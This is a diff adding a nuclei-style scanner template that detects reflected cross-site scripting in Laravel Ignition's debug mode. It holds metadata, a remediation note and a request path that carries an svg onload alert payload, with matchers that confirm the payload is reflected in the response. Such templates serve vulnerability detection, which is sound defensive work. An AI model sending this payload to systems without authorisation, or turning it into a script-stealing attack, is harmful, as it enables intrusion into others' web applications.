@@ -1,0 +1,40 @@
+id: laravel-ignition-xss
+name: Laravel Ignition - Cross-Site Scripting
+author: 0x_Akoko
+severity: high
+description: Laravel Ignition contains a cross-site scripting vulnerability when debug mode is enabled.
+tags:
+- laravel
+- xss
+- ignition
+- vuln
+- nuclei
+references:
+- https://www.acunetix.com/vulnerabilities/web/laravel-ignition-reflected-cross-site-scripting/
+- https://github.com/facade/ignition/issues/273
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  remediation: 'Disable debug mode by setting APP_DEBUG to false.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /_ignition/scripts/--><svg%20onload=alert(document.domain)>
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - 'Undefined index: --><svg onload=alert(document.domain)> in file'
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 500
